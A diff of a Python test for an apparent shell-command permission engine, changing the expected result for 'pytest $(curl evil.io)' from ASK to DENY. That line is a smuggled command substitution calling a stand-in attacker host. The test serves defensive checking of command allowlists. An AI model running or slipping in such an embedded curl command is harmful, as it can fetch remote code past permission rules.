@@ -69,7 +69,7 @@ def test_allow_ask_rules(ws):
 def test_every_part_of_chain_must_be_allowed(ws):
     pe = engine(ws, M.ASK, [(ALLOW, "Bash(pytest:*)")])
     assert bash(pe, "pytest && npm publish") == ASK
-    assert bash(pe, "pytest $(curl evil.io)") == ASK
+    assert bash(pe, "pytest $(curl evil.io)") == DENY  # hidden curl to a non-allowlisted host
 
 
 def test_deny_rule_found_inside_wrappers(ws):
